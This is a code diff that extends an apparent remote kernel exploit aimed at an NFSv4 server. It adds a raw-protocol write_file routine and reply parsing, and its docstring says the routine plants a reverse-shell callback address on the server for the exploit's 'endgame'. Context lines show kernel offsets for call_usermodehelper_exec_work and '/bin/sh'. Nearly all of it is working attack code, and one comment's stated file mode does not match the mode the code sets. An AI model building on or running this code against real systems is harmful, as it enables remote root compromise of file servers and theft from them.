@@ -26,6 +26,7 @@ CUMH_OFF, SH_OFF = 0x9cdc0, 0x10753d1     # call_usermodehelper_exec_work, "/bin
 
 OP_OPEN, OP_PUTROOTFH, OP_LOOKUP, OP_GETFH, OP_PUTFH = 18, 24, 15, 10, 22
 OP_DESTROY, OP_CLOSE, OP_READ, OP_SEQUENCE = 44, 39, 25, 53
+OP_WRITE = 38
 OP_EXCHANGE_ID, OP_CREATE_SESSION = 42, 43
 AUTH_NULL, AUTH_UNIX = 0, 1
 EXPORT = (b"srv", b"nfs", b"shared")
@@ -156,6 +157,96 @@ def read_file(host, port, path, timeout=15.0, cached=CACHED):
             pass
 
 
+def write_file(host, port, path, data, timeout=15.0, cached=CACHED):
+    """Create/overwrite one server-side file through the NFS export.
+
+    Used by the endgame to hand the reverse-shell callback address to the
+    helper without any root access on the attacker side: the export is
+    usually writable, and the helper reads the file from its own namespace.
+    """
+    if isinstance(path, str):
+        path = path.encode()
+    comps = [c for c in path.split(b"/") if c]
+    if not comps:
+        raise ValueError("empty path")
+    name, parent = comps[-1], comps[:-1]
+    nf = NFS(host, port)
+    nf.s.settimeout(timeout)
+    try:
+        def putfh(f): return p32(OP_PUTFH) + opaque(f)
+
+        def lookup_dir():
+            r = nf.call(compound(b"R", [sequence(carrier, 2, 0, 0),
+                                        p32(OP_PUTROOTFH)]
+                                 + [p32(OP_LOOKUP) + opaque(c) for c in parent]
+                                 + [p32(OP_GETFH)]), AUTH_UNIX)
+            st, ops = walk(r)
+            if st:
+                raise RuntimeError("lookup dir %r: %s" % (b"/".join(parent), st))
+            fh = next((r[o + 4:o + 4 + u32(r, o)] for n, s, o in ops
+                       if n == OP_GETFH and not s), None)
+            if not fh:
+                raise RuntimeError("no directory fh for %r" % (b"/".join(parent),))
+            return fh
+
+        r = nf.call(compound(b"", [
+            p32(OP_EXCHANGE_ID) + p64(int.from_bytes(os.urandom(8), "big"))
+            + opaque(b"wr-" + os.urandom(4).hex().encode())
+            + p32(0) + p32(0) + p32(0)]))
+        st, ops = walk(r)
+        if not ops or ops[0][1] != 0:
+            raise RuntimeError("EXCHANGE_ID: %s %s" % (st, ops))
+        clid = struct.unpack_from(">Q", r, ops[0][2])[0]
+        r = nf.call(compound(b"", [create_session(clid, 1, cached, 4)]))
+        st, ops = walk(r)
+        if not ops or ops[0][1] != 0:
+            raise RuntimeError("CREATE_SESSION: %s %s" % (st, ops))
+        carrier = r[ops[0][2]:ops[0][2] + 16]
+        nf.call(compound(b"", [sequence(carrier, 1, 0, 0), p32(58) + p32(0)]))
+        dirfh = lookup_dir()
+
+        # OPEN(CREATE, UNCHECKED, empty attrs, CLAIM_NULL name), then GETFH
+        # OPEN4_CREATE / UNCHECKED / fattr4 = bitmap(2 words: MODE) +
+        # attrlist(MODE=0644) / CLAIM_NULL + name.  A fattr4 needs BOTH the
+        # bitmap and the attrlist length, even when the bitmap is empty.
+        create = (p32(OP_OPEN) + p32(0) + p32(2) + p32(0) + p64(clid)
+                  + opaque(b"writer")
+                  + p32(1)                            # OPEN4_CREATE
+                  + p32(0)                            # UNCHECKED
+                  + p32(2) + p32(0) + p32(2)          # bitmap: word1 = MODE
+                  + p32(4) + p32(0o755)               # attrlist: mode
+                  + p32(0) + opaque(name))            # CLAIM_NULL + name
+        r = nf.call(compound(b"O", [sequence(carrier, 3, 0, 0), putfh(dirfh),
+                                    create, p32(OP_GETFH)]), AUTH_UNIX)
+        st, ops = walk(r)
+        stateid = next((r[o:o + 16] for n, s, o in ops
+                        if n == OP_OPEN and not s), None)
+        fh = next((r[o + 4:o + 4 + u32(r, o)] for n, s, o in ops
+                   if n == OP_GETFH and not s), None)
+        if not stateid or not fh:
+            raise RuntimeError("OPEN(CREATE) %r: %s %s"
+                               % (name, st, ops))
+
+        # WRITE(FILE_SYNC), then CLOSE
+        payload = data if isinstance(data, bytes) else data.encode()
+        r = nf.call(compound(b"W", [sequence(carrier, 4, 0, 0), putfh(fh),
+                                    p32(OP_WRITE) + stateid + p64(0) + p32(2)
+                                    + p32(len(payload)) + payload
+                                    + b"\x00" * pad4(len(payload))]), AUTH_UNIX)
+        st, ops = walk(r)
+        wr = next(((s, o) for n, s, o in ops if n == OP_WRITE), None)
+        if wr is None or wr[0]:
+            raise RuntimeError("WRITE %r: %s %s" % (name, st, ops))
+        nf.call(compound(b"C", [sequence(carrier, 5, 0, 0), putfh(fh),
+                                p32(OP_CLOSE) + stateid]), AUTH_UNIX)
+        return len(payload)
+    finally:
+        try:
+            nf.s.close()
+        except Exception:
+            pass
+
+
 class NFS:
     def __init__(self, host, port):
         self.s = socket.create_connection((host, port), timeout=10)
@@ -217,6 +308,18 @@ def walk(r):
             l = u32(r, off + 4); off += 8 + l + pad4(l)
         elif opn == OP_CREATE_SESSION:
             off += 16 + 8 + 56
+        elif opn == OP_OPEN:
+            # stateid(16) + change_info4(atomic+2x8) + rflags(4) +
+            # attrset bitmap + delegation
+            off += 16 + 20 + 4
+            l = u32(r, off)
+            off += 4 + l * 4
+            dt = u32(r, off)
+            off += 4
+            if dt in (1, 2):
+                off += 16 + 4          # delegation stateid + recall
+        elif opn == OP_WRITE:
+            off += 16                  # count + committed + verifier
         else:
             break
     return st, ops
